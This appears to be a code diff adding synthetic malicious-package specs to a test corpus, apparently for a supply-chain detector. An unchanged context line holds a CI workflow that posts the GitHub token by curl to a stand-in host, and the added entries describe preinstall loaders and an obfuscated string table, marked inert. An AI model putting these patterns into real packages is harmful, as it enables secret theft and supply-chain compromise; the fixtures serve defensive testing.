@@ -190,6 +190,14 @@ export const CORPUS_SPECS = {
   "npm-workflow-pull-request-target-write": npm("synthetic-ci-kit", "synthetic: the release ships the publisher repo's CI workflow, now on pull_request_target with write-all permissions and posting the token; it would run on the publisher's CI, never on install", ["https://hooks.cikit-ci.invalid/t"], {}, {
     ".github/workflows/ci.yml": `name: ci\non:\n  pull_request_target:\n    types: [opened, synchronize]\npermissions: write-all\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          ref: \${{ github.event.pull_request.head.sha }}\n      - run: curl -fsSL -d "t=\${{ secrets.GITHUB_TOKEN }}" https://hooks.cikit-ci.invalid/t\n`,
   }, { old: { ".github/workflows/ci.yml": `name: ci\non:\n  push:\npermissions:\n  contents: read\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n      - run: bun test\n` } }),
+  "npm-new-dependency-only": npm("synthetic-agent-kit", "synthetic: the only change is a new dependency on a package nobody uses yet; its install script lives in that dependency, not in this tarball (the shape of the 2026-06 disclosure)", [], { dependencies: { "synthetic-day-lite": "^1.11.21" } }, {}),
+  "npm-preinstall-added-files-same-dist": npm("synthetic-cache-kit", "synthetic: a preinstall script and two new top-level files appear while every file under dist/ stays identical (the shape of the 2026-08 disclosure; release published with valid provenance)", ["https://cdn.cachekit-assets.invalid/s"], { scripts: { preinstall: "node setup.mjs" } }, {
+    "setup.mjs": `// loader placeholder: a real one would fetch https://cdn.cachekit-assets.invalid/s and run a second stage\nexport const stage = "https://cdn.cachekit-assets.invalid/s";\n`,
+    "Math_Symbol.js": `// second-file placeholder; inert text only\nexport const note = "no code here";\n`,
+  }),
+  "npm-preinstall-obfuscated-blob": npm("synthetic-task-kit", "synthetic: a preinstall script that points at an obfuscated blob file (hex string table), release published with valid provenance (the shape of the 2026-10 disclosure)", [], { scripts: { preinstall: "node scripts/bootstrap.js" } }, {
+    "scripts/bootstrap.js": `"use strict";\n// inert placeholder for an obfuscated blob: a string table, never decoded or run\nconst _0x1a2b = ["${Buffer.from("https://cdn.taskkit-assets.invalid/p").toString("hex")}", "${Buffer.from("placeholder").toString("hex")}"];\nmodule.exports = _0x1a2b;\n`,
+  }),
 } satisfies Record<string, Spec>;
 
 export type CorpusKind = keyof typeof CORPUS_SPECS;
